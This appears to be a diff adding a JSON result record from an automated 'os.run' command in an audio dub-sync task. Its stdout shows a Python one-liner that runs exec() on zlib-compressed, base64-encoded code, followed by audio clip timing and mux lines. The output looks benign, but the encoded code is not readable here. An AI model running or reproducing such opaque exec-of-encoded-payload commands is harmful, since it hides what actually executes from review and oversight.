@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-ig-dgx-sync-v3-mix-001",
+  "replyTo": "task-20261202-ig-dgx-sync-v3-mix-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T11:01:16.489782+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJyNVMGOmzAQvfMV3Awb40AgyYaI055adaOV2kqVoqhywCRWg7Fsk4S/79hQbbrNrnox43kzzzPDs3kjW2V83e2lakumNaZK0R5f6JnhhpqjV6u28SVYJ773+RD+YgFFDSuyLInj9aZQbSeqYD4nj8nqwSLhuu1M4ciIWwN0RHgb78KHjccNa3SxDRA/RNXhGlXdPkpII1OEY5ySBU5IHOIA6V6UkY5HaEHSOd60gr2BZwOcxGR+F09HPCXZXTwb8Vv+9Aafj/jqhn82vwlYDAGz2TsFLkd8SZL4Hv444OkMOr8Dr0Z4QRb36KFvh2cZGeGYrLJw59Wt8gVtGDa47AzWkrHK58J30889nxZbVNeNZAeEUXSGhSnVKrvhsDzl089cdDr6SkW1b69TNLFsO8/ntQ+EOZ0AQWQQ1kYF4IAj/cFHa8gHEYBaCjSxsDs8BGaL6GRxYvYYWsKaOEsNNE46GEkuWZ4gIFTFqzaJ6kRAcUml6RT7CQKToLFvqmO4PLLylzPDdf9WduAiVsb73jAdKKJNBbnhWrZ6FK4ZNSuKhovgxETQh3gTQUDo+XaO3A5OUXFggQhzyN4CNuG7oqHXIEpny8UjtqnWWuJXfNJv+S4EEqm4MAF6+vLpBWH3V5A2VMH0DEZVB+0PlYiprQSnkHMp7C0krYRy/v0b49VxGjinBEJhjpc9NHshmhlRHqkQ7KSDZPRo2sgLr8wxmI2eWkEd9rhh7OC8KBCHc+sAmiCmHWYWWrA8tZoFofe3bvqPxfPMKk6nVDFBo7FkxSTlilVReWJURGd7f7N3VXe3z6ihEj5xfrNJcmo3pfOVreyHnXVSJzQrVTQ8US6rPdcnetBgT2qqzfg7Pix9rGKo3JW9W/+nQg27/rF4w+zjuIpBgoMsnr//AAEQxSBNlG3FsFMpjHQbwQMb57twTbVm8PbeRhVF7P0GkajNbw==')).decode())\nCLIP ig-dgx-dub-1.mp3 start 0 dur 3.6\nCLIP sync-s01.mp3 start 6.35 dur 4.191\nCLIP sync-s02.mp3 start 10.55 dur 2.786\nCLIP sync-s03.mp3 start 13.45 dur 2.786\nCLIP sync-s04.mp3 start 16.35 dur 2.902\nCLIP sync-s05.mp3 start 19.55 dur 2.781\nCLIP sync-s06.mp3 start 22.35 dur 1.989\nCLIP sync-s07.mp3 start 27.1 dur 3.425\nCLIP sync-s08.mp3 start 32.6 dur 2.531\nCLIP sync-s09.mp3 start 36.65 dur 2.285\nCLIP sync-s10.mp3 start 44.5 dur 9.347\nMUX 0 \n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-143116.log",
+    "duration_ms": 6276,
+    "success": true
+  }
+}
